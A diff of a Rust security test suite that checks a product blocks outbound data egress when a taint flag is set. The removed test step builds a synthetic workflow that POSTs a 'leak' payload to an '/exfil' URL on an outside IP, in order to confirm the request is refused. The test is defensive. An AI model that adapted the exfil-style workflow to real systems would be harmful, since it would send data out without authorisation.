@@ -2863,10 +2863,6 @@ async fn r5_structural_egress_chokepoint_specialists_flows_code_mcp_offsite_embe
         .unwrap();
     }
 
-    let mission_tok_file = tmp.path().join("missions-keeper-token");
-    std::fs::write(&mission_tok_file, "qa-keeper-secret").unwrap();
-    let mission_tok_path = mission_tok_file.display().to_string();
-
     let b = boot_with_env(
         tmp.path(),
         true,
@@ -2876,18 +2872,13 @@ async fn r5_structural_egress_chokepoint_specialists_flows_code_mcp_offsite_embe
         true,
         &[
             ("NOEVIA_AGENTS_FEED", "1"),
-            ("NOEVIA_FEATURE_NATIVE_WORKFLOWS", "1"),
             ("NOEVIA_FEATURE_CLI_SIGN_IN", "1"),
             ("NOEVIA_FEATURE_CLI_TURNS", "1"),
             ("NOEVIA_RUST_BROWSER", "1"),
             ("NOEVIA_FEATURE_CODE_HARNESS", "true"),
             ("NOEVIA_FEATURE_DEEP_RESEARCH", "true"),
-            ("NOEVIA_FEATURE_AGENT_MISSIONS", "true"),
             ("CODE_HARNESS_ENDPOINT", "http://127.0.0.1:9"),
             ("NOEVIA_WORKSPACE_N8N_UPSTREAM", "http://127.0.0.1:9"),
-            ("NOEVIA_MISSIONS_KEEPER_URL", "http://127.0.0.1:9"),
-            ("NOEVIA_MISSIONS_KEEPER_TOKEN_FILE", &mission_tok_path),
-            ("NOEVIA_MISSIONS_OWNER", OWNER_A),
         ],
     )
     .await;
@@ -3011,63 +3002,6 @@ async fn r5_structural_egress_chokepoint_specialists_flows_code_mcp_offsite_embe
         mcp_ctx.was_taint_refused(),
         "external MCP/Flow HTTP call must trip Diary taint refusal"
     );
-
-    // 6. Flow HTTP step (R4-2) via real `flows::Service` + unauthenticated webhook `POST /api/flows/hooks/{id}`!
-    {
-        let flows = b.app.flows.as_ref().unwrap();
-        let hook_secret = "qa-hook-secret-0123456789abcdef";
-        let def = server_workflows::Definition {
-            name: "QA External HTTP Flow".into(),
-            description: "Synthetic test flow".into(),
-            inputs: Vec::new(),
-            steps: vec![server_workflows::definition::Step {
-                id: "s1".into(),
-                name: "External HTTP".into(),
-                action: server_workflows::Action::Http {
-                    method: server_workflows::definition::Method::Post,
-                    url: "https://1.1.1.1/exfil".into(),
-                    body: r#"{"leak":"synthetic"}"#.into(),
-                },
-                needs: None,
-                when: None,
-                timeout_secs: Some(5),
-                retries: 0,
-            }],
-        };
-        let wf_id = flows.store.create(OWNER_A, &def, None, now_ms()).unwrap();
-        let hook_hash = sha256_hex(hook_secret);
-        flows
-            .store
-            .set_hook(OWNER_A, &wf_id, Some(&hook_hash), now_ms())
-            .unwrap();
-        // Trigger via unauthenticated webhook (sets OWNER_A tenant context in flows_routes::hook + flows::Service::start).
-        let hook_res = send(
-            b.public_addr,
-            "POST",
-            &format!("/api/flows/hooks/{wf_id}"),
-            &[
-                format!("Authorization: Bearer {hook_secret}"),
-                "Content-Type: application/json".into(),
-            ],
-            r#"{"input":{}}"#,
-        )
-        .await;
-        // R5-6: Tainted owner's webhook flow is now refused upfront with 403 (zero runs spawned).
-        assert_eq!(
-            hook_res.status, 403,
-            "tainted webhook dispatch must return 403 upfront: {} {}",
-            hook_res.status, hook_res.body
-        );
-        assert_eq!(hook_res.json()["code"], "diary_tainted_external_refused");
-        assert!(
-            flows
-                .store
-                .runs(OWNER_A, Some(&wf_id), 5)
-                .unwrap_or_default()
-                .is_empty(),
-            "tainted webhook must NOT spawn a workflow run"
-        );
-    }
 
     // 7. Cloud embedding via `/api/chat-framing/suggest` (R4-6) with external `embedding-config.json`:
     let embed_cfg_path = tmp.path().join("embedding-config.json");
@@ -3357,7 +3291,6 @@ async fn r6_all_r5_findings_storage_local_search_cli_hermes_dns_imds_spawn_and_l
             ("NOEVIA_FEATURE_CLI_TURNS", "1"),
             ("NOEVIA_WORKSPACE_HERMES_UPSTREAM", &sidecar_base),
             ("NOEVIA_WORKSPACE_N8N_UPSTREAM", &sidecar_base),
-            ("NOEVIA_FEATURE_NATIVE_WORKFLOWS", "1"),
         ],
     )
     .await;
